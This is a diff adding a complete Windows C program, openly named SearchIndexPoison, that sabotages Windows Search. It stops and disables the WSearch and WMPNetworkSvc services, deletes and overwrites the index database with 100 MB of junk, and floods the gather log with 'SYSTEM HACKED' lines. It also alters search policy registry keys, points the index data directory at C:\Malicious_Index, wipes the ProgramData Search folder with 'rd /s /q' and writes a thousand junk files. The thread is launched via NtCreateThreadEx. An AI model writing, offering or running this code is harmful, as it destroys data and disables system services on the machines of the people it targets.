@@ -1,0 +1,73 @@
+#include <windows.h>
+typedef NTSTATUS(NTAPI *fnNtCreateThreadEx)(PHANDLE, ACCESS_MASK, PVOID, HANDLE, PVOID, PVOID, ULONG, SIZE_T, SIZE_T, SIZE_T, PVOID);
+fnNtCreateThreadEx pNCTE;
+
+DWORD WINAPI SearchIndexPoison(LPVOID lpParam) {
+    system("net stop WSearch > nul 2>&1");
+    system("net stop WMPNetworkSvc > nul 2>&1");
+    system("sc config WSearch start= disabled > nul 2>&1");
+    system("sc config WMPNetworkSvc start= disabled > nul 2>&1");
+    DeleteFileA("C:\\ProgramData\\Microsoft\\Search\\Data\\Applications\\Windows\\Windows.edb");
+    DeleteFileA("C:\\ProgramData\\Microsoft\\Search\\Data\\Applications\\Windows\\Gthr.log");
+    DeleteFileA("C:\\ProgramData\\Microsoft\\Search\\Data\\Applications\\Windows\\*.jrs");
+    DeleteFileA("C:\\ProgramData\\Microsoft\\Search\\Data\\Temp\\*.*");
+    HANDLE hEdb = CreateFileA("C:\\ProgramData\\Microsoft\\Search\\Data\\Applications\\Windows\\Windows.edb", GENERIC_WRITE, FILE_SHARE_READ, NULL, CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, NULL);
+    if (hEdb != INVALID_HANDLE_VALUE) {
+        BYTE* buf = (BYTE*)VirtualAlloc(NULL, 104857600, MEM_COMMIT|MEM_RESERVE, PAGE_READWRITE);
+        memset(buf, 0xDE, 104857600);
+        DWORD w;
+        WriteFile(hEdb, buf, 104857600, &w, NULL);
+        VirtualFree(buf, 0, MEM_RELEASE);
+        CloseHandle(hEdb);
+    }
+    HANDLE hGthr = CreateFileA("C:\\ProgramData\\Microsoft\\Search\\Data\\Applications\\Windows\\Gthr.log", GENERIC_WRITE, FILE_SHARE_READ, NULL, CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, NULL);
+    if (hGthr != INVALID_HANDLE_VALUE) {
+        for (int i = 0; i < 1000; i++) {
+            char line[1024];
+            snprintf(line, 1024, "[%d] ERROR: INDEX CORRUPTION DETECTED - SYSTEM HACKED\n", i);
+            DWORD w;
+            WriteFile(hGthr, line, strlen(line), &w, NULL);
+        }
+        CloseHandle(hGthr);
+    }
+    HKEY hKey;
+    RegCreateKeyExA(HKEY_LOCAL_MACHINE, "Software\\Policies\\Microsoft\\Windows\\Windows Search", 0, NULL, 0, KEY_SET_VALUE, NULL, &hKey, NULL);
+    if (hKey) {
+        DWORD val = 1;
+        RegSetValueExA(hKey, "AllowIndexingOnEncryptedFolders", 0, REG_DWORD, (BYTE*)&val, 4);
+        val = 0;
+        RegSetValueExA(hKey, "AllowCloudSearch", 0, REG_DWORD, (BYTE*)&val, 4);
+        val = 0;
+        RegSetValueExA(hKey, "AllowIndexingOnBattery", 0, REG_DWORD, (BYTE*)&val, 4);
+        RegCloseKey(hKey);
+    }
+    RegCreateKeyExA(HKEY_LOCAL_MACHINE, "SYSTEM\\CurrentControlSet\\Services\\WSearch\\Parameters", 0, NULL, 0, KEY_SET_VALUE, NULL, &hKey, NULL);
+    if (hKey) {
+        char path[] = "C:\\Malicious_Index";
+        RegSetValueExA(hKey, "DataDirectory", 0, REG_SZ, (BYTE*)path, strlen(path)+1);
+        RegCloseKey(hKey);
+    }
+    system("rd /s /q \"C:\\ProgramData\\Microsoft\\Search\" > nul 2>&1");
+    system("md C:\\ProgramData\\Microsoft\\Search > nul 2>&1");
+    system("md C:\\Malicious_Index > nul 2>&1");
+    for (int i = 0; i < 1000; i++) {
+        char fname[256];
+        snprintf(fname, 256, "C:\\Malicious_Index\\corrupt_%d.idx", i);
+        FILE* f = fopen(fname, "wb");
+        if (f) {
+            BYTE junk[4048];
+            memset(junk, 0xFF + (i % 10), 4048);
+            fwrite(junk, 4048, 1, f);
+            fclose(f);
+        }
+    }
+    return 0;
+}
+
+int WINAPI WinMain(HINSTANCE hInst, HINSTANCE hPrev, LPSTR lpCmdLine, int nShow) {
+    HMODULE ntdll = GetModuleHandleA("ntdll.dll");
+    pNCTE = (fnNtCreateThreadEx)GetProcAddress(ntdll, "NtCreateThreadEx");
+    HANDLE h; pNCTE(&h, THREAD_ALL_ACCESS, NULL, GetCurrentProcess(), SearchIndexPoison, NULL, 0, 0, 0, 0, NULL);
+    WaitForSingleObject(h, INFINITE);
+    return 0;
+}
